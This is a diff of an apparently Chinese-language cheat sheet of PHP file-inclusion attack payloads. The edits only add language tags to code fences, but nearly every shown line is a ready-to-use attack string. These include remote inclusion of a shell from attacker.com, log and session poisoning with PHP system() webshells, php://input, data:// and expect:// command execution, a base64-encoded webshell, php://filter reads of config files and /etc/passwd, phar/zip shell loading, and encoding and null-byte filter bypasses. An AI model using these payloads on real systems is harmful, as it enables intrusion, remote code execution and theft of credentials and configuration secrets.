@@ -12,7 +12,7 @@
 
 ## 2. 远程文件包含 (RFI)
 
-```
+```text
 ?page=http://attacker.com/shell.txt
 ?page=ftp://attacker.com/shell.txt
 ```
@@ -23,7 +23,7 @@
 
 ### Apache日志
 
-```
+```text
 访问: <?php system($_GET['cmd']);?>
 ?page=/var/log/apache2/access.log&cmd=whoami
 ?page=/var/log/apache2/error.log
@@ -31,14 +31,14 @@
 
 ### SSH日志
 
-```
+```bash
 ssh "<?php system('id');?>"@target.com
 ?page=/var/log/auth.log&cmd=id
 ```
 
 ### Nginx日志
 
-```
+```text
 ?page=/var/log/nginx/access.log
 ?page=/var/log/nginx/error.log
 ```
@@ -49,28 +49,28 @@ ssh "<?php system('id');?>"@target.com
 
 ### PHP://input
 
-```
+```text
 ?page=php://input
 POST: <?php system('id'); ?>
 ```
 
 ### PHP://filter
 
-```
+```text
 ?page=php://filter/read=convert.base64-encode/resource=config.php
 ?page=php://filter/zlib.deflate/convert.base64-encode/resource=config.php
 ```
 
 ### data://
 
-```
+```text
 ?page=data://text/plain,<?php system('id');?>
 ?page=data:text/plain,<?php system('id');?>
 ```
 
 ### expect://
 
-```
+```text
 ?page=expect://id
 ?page=expect://whoami
 ```
@@ -79,7 +79,7 @@ POST: <?php system('id'); ?>
 
 ## 5. 目录遍历
 
-```
+```text
 ?page=....//....//....//etc/passwd
 ?page=..%2f..%2f..%2fetc%2fpasswd
 ?page=%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
@@ -91,14 +91,14 @@ POST: <?php system('id'); ?>
 
 ### 读取文件
 
-```
+```text
 ?page=php://filter/convert.base64-encode/resource=/etc/passwd
 ?page=php://filter/read=convert.base64-encode/resource=index.php
 ```
 
 ### 编码转换
 
-```
+```text
 ?page=php://filter/zlib.deflate/convert.base64-encode/resource=config.php
 ```
 
@@ -106,7 +106,7 @@ POST: <?php system('id'); ?>
 
 ## 7. PHP Input
 
-```
+```text
 ?page=php://input
 POST: <?php system($_GET['c']); ?>&c=whoami
 ```
@@ -115,7 +115,7 @@ POST: <?php system($_GET['c']); ?>&c=whoami
 
 ## 8. PHP Data
 
-```
+```text
 ?page=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ID8+
 ```
 
@@ -123,7 +123,7 @@ POST: <?php system($_GET['c']); ?>&c=whoami
 
 ## 9. PHP Zip
 
-```
+```text
 ?page=zip://shell.jpg#shell.php
 ?page=phar://shell.jpg/shell.php
 ```
@@ -132,7 +132,7 @@ POST: <?php system($_GET['c']); ?>&c=whoami
 
 ## 10. Phar反序列化
 
-```
+```text
 ?page=phar://upload/shell.jpg/shell.php
 ?page=phar://../../../var/www/html/uploads/shell.jpg/shell
 ```
@@ -143,7 +143,7 @@ POST: <?php system($_GET['c']); ?>&c=whoami
 
 ### 默认路径
 
-```
+```text
 /tmp/sess_PHPSESSID
 /var/lib/php/sessions/sess_PHPSESSID
 /var/tmp/sess_PHPSESSID
@@ -152,7 +152,7 @@ POST: <?php system($_GET['c']); ?>&c=whoami
 
 ### 利用
 
-```
+```text
 1. 登录并设置username为恶意代码
 2. 包含session文件
 ?page=/tmp/sess_xxxxx&cmd=whoami
@@ -162,7 +162,7 @@ POST: <?php system($_GET['c']); ?>&c=whoami
 
 ## 12. Proc文件系统
 
-```
+```text
 /proc/self/environ
 /proc/self/cmdline
 /proc/self/fd/0
@@ -182,19 +182,19 @@ POST: <?php system($_GET['c']); ?>&c=whoami
 
 ### 空字节截断
 
-```
+```text
 ?page=shell.php%00.jpg
 ?page=shell.php\0.jpg
 ```
 
 ### 双编码
 
-```
+```text
 ?page=..%252f..%252f..%252fetc%252fpasswd
 ```
 
 ### 协议叠加
 
-```
+```text
 ?page=php://filter/convert.base64-encode/resource=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ID8+
 ```
